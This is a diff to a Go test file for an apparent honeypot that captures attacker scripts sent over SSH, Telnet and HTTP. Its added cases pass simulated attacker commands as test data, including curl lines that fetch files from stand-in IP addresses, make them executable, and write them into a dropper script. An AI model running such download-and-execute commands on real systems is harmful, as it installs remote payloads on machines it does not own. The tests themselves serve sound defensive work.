@@ -148,6 +148,45 @@ return (async () => { const cp = require('child_process'); return cp.execSync('i
 	if got, ok := col.find("inline.py"); !ok || !strings.Contains(got, "import os, urllib.request") {
 		t.Errorf("inline.py = (%q, %v) (all=%v)", got, ok, col.names())
 	}
+
+	// 5. Shell-within-shell one-liners (SSH/Telnet) must NOT upload as inline.sh,
+	//    unless written out to a file; HTTP shell one-liners still upload.
+	for _, auth := range []string{"password", "ssh/password", "telnet"} {
+		srv.Runner.Exec(t.Context(), &holodeck.ExecRequest{
+			RemoteAddr: "198.51.100.60:40005",
+			AuthMethod: auth,
+			User:       "root",
+			Cmd:        `sh -c 'printf "\n%s|%s\n" "check_1234567890" "check_1234567890"'`,
+		})
+	}
+	if _, found := col.find("inline.sh"); found {
+		t.Errorf("shell-in-shell sh -c unexpectedly recorded inline.sh (all=%v)", col.names())
+	}
+
+	// Writing a script file from within a shell still captures the written file.
+	srv.Runner.Exec(t.Context(), &holodeck.ExecRequest{
+		RemoteAddr: "198.51.100.60:40006",
+		AuthMethod: "password",
+		User:       "root",
+		Cmd:        "sh -c 'printf \"%s\\n\" \"#!/bin/sh\" \"curl -sL http://198.51.100.9/x -o /tmp/x && chmod +x /tmp/x\" > /tmp/drop.sh'",
+	})
+	if got, ok := col.find("/tmp/drop.sh"); !ok || !strings.Contains(got, "chmod +x /tmp/x") {
+		t.Errorf("written /tmp/drop.sh = (%q, %v) (all=%v)", got, ok, col.names())
+	}
+	if _, found := col.find("inline.sh"); found {
+		t.Errorf("shell-in-shell file writer unexpectedly recorded inline.sh (all=%v)", col.names())
+	}
+
+	// Shell script sent through an HTTP request still extracts inline.sh.
+	srv.Runner.Exec(t.Context(), &holodeck.ExecRequest{
+		RemoteAddr: "198.51.100.60:40007",
+		AuthMethod: "http/unrouted-injection",
+		User:       "root",
+		Cmd:        `bash -c 'curl -sL http://198.51.100.1/s -o /tmp/s && chmod +x /tmp/s'`,
+	})
+	if got, ok := col.find("inline.sh"); !ok || !strings.Contains(got, "chmod +x /tmp/s") {
+		t.Errorf("http inline.sh = (%q, %v) (all=%v)", got, ok, col.names())
+	}
 }
 
 func TestHandlerScriptExtractionForKestraPHPUnitCodeRunnerAndWebShell(t *testing.T) {
